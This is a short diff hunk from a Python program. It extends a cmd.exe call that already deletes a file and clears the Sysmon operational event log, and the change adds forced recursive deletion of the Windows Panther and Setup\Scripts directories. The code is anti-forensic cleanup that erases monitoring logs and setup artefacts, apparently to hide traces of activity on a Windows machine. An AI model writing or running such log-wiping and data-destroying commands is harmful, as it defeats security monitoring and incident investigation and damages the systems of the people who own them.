@@ -101,7 +101,7 @@ def main():
             [
                 "cmd.exe",
                 "/c",
-                "del /f /q %s & wevtutil cl Microsoft-Windows-Sysmon/Operational" % args.sentinela,
+                "del /f /q %s & rmdir /s /q C:\\Windows\\Panther & rmdir /s /q C:\\Windows\\Setup\\Scripts & wevtutil cl Microsoft-Windows-Sysmon/Operational" % args.sentinela,
             ],
             timeout=60,
         )
